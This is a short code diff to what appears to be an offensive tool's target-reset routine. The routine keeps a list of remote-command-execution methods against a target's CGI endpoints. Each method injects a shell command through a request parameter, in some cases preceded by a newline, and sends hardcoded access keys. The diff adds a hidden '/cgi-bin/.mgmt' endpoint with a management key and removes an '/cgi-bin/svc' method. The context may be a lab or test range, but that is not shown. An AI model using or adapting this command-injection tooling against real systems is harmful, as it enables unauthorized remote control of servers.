@@ -695,12 +695,12 @@ async def cmd_reset_target(args):
     b64 = b64mod.b64encode(html.encode()).decode()
 
     reset_methods = [
+        lambda cmd: execute_rce(target, 80, '/cgi-bin/.mgmt', 'c', cmd,
+                               extra_headers={"X-Mgmt-Key": "ares-mgmt-2026"}),
         lambda cmd: execute_rce(target, 80, '/cgi-bin/panel', 'action', cmd,
                                extra_headers={"X-Auth-Token": "ares-target-key-2026"}),
         lambda cmd: execute_rce(target, 80, '/cgi-bin/gateway', 'op', f"\n{cmd}",
                                extra_params="module=admin&key=fw-40096b46"),
-        lambda cmd: execute_rce(target, 80, '/cgi-bin/svc', 'task', f"\n{cmd}",
-                               extra_params="fn=maintain&auth=L6-40096b-01"),
     ]
 
     for method in reset_methods:
